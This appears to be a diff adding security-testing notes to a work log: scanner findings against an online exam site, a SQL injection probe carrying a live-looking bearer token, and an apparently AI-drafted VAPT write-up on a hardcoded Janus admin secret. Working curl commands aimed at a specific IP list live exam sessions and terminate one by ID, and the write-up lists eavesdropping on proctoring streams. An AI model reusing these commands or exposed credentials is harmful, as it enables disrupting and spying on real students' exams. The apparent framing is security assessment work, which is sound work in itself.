@@ -111,3 +111,124 @@ Activity for the day:-
    - Understanding the functionality 
 Project Manager:  Kiran Sir 
 Reporting Manager: Biswajeet Sir
+
+
+
+
+[sourceleaks] [http] [medium] https://assessments.edusphere.in/results/
+
+[some-PIIs] [http] [medium] https://assessments.edusphere.in/results [""]
+
+[tongda_sqli2022] [http] [high] https://assessments.edusphere.in/results/general/management_center/portal/oa_engine/engine_manage_bulletin_number/query.php
+
+[CVE-2019-19985] [http] [medium] https://assessments.edusphere.in/results/wp-admin/admin.php?page=download_report&report=users&status=all
+
+# Test basic SQL injection
+curl -k -H "Authorization: Bearer eyJhbGciOiJIUzM4NCJ9.eyJuYW1lIjoiYXNfcmVzdWx0MSIsImlkIjoiNGZlYmM2NzItNDAzZi00NzEyLWIyZDAtMjNjM2JhNTZjYTliIiwiZW1haWwiOiJhc19yZXN1bHQxQHVwZ3JhZC5jb20iLCJ1c2VybmFtZSI6ImFzX3Jlc3VsdDEiLCJyb2xlcyI6WyJST0xFX1JFU1VMVCJdLCJzdWIiOiJhc19yZXN1bHQxIiwiaWF0IjoxNzU4NjM0NTkwLCJleHAiOjE3NjM4MTg1OTB9.5nOQLm451kUjLnCtJw1P5egn7nwYQqTMiwYKmanEiFVFttgjomIpzYtqPxczGBIq" \
+"https://assessments.edusphere.in/results/general/management_center/portal/oa_engine/engine_manage_bulletin_number/query.php?bulletin_number=1'"
+
+
+
+
+http://65.1.154.29:7088/admin 
+for noSQL
+
+
+# 🔴 **CRITICAL SECURITY FINDINGS - VAPT ANALYSIS**
+
+## **📊 SEVERITY ASSESSMENT: CRITICAL (CVSS 9.8+)**
+
+## **🔍 WHAT YOU FOUND:**
+
+### **1. Hardcoded Janus Admin Credentials**
+
+javascript
+
+admin_secret:"janusoverlord"
+
+- **Critical vulnerability** - Full administrative access to WebRTC infrastructure
+    
+
+### **2. Internal Infrastructure Exposure**
+
+javascript
+
+fetch("http://65.1.154.29:7088/admin"
+
+- Internal server IP and port exposed
+    
+- Direct database/internal service access patterns
+    
+
+### **3. Business Logic Flaws**
+
+- Session limit bypass logic (`<= 600` sessions)
+    
+- Proctor/user role manipulation opportunities
+    
+- Room joining without proper validation
+
+---
+
+# **ACTIVE SESSION DISCOVERED**
+curl -X POST http://65.1.154.29:7088/admin -H "Content-Type: application/json" -d '{"janus":"list_sessions","transaction":"abc123","admin_secret":"janusoverlord"}'
+{
+   "janus": "success",
+   "transaction": "abc123",
+   "sessions": [
+      5331514961762402
+   ]
+}                   
+
+VULNERABILITY DESCRIPTION:
+-------------------------
+Hardcoded Janus admin credentials exposed in client-side JavaScript,
+providing full administrative access to WebRTC infrastructure supporting
+online exam proctoring system.
+
+TECHNICAL EVIDENCE:
+------------------
+✅ Admin API Access Confirmed:
+   curl -X POST http://65.1.154.29:7088/admin \
+     -d '{"janus":"list_sessions","admin_secret":"janusoverlord"}'
+
+✅ Response Confirmed Active Session:
+   {
+     "janus": "success",
+     "sessions": [5331514961762402]  # ACTIVE EXAM SESSION
+   }
+
+EXPOSED CREDENTIALS:
+-------------------
+- Admin Secret: janusoverlord
+- Endpoint: http://65.1.154.29:7088/admin
+- Port: 7088 (Janus Admin API)
+
+DEMONSTRATED ATTACK VECTORS:
+---------------------------
+1. SESSION ENUMERATION:
+  `` curl -X POST http://65.1.154.29:7088/admin \
+     -d '{"janus":"list_sessions","admin_secret":"janusoverlord"}'````
+     
+     
+response 
+curl -X POST http://65.1.154.29:7088/admin -H "Content-Type: application/json" -d '{"janus":"list_sessions","transaction":"abc123","admin_secret":"janusoverlord"}'
+{
+   "janus": "success",
+   "transaction": "abc123",
+   "sessions": [
+      5354144171464575
+   ]
+}
+
+
+
+2. SESSION TERMINATION:
+   `curl -X POST http://65.1.154.29:7088/admin \
+     -d '{"janus":"destroy_session","admin_secret":"janusoverlord","session_id":5331514961762402}'``
+
+3. REAL-TIME MONITORING:
+   - Eavesdrop on video/audio streams
+   - Join proctoring sessions unnoticed
+   - Monitor student exam activity
+
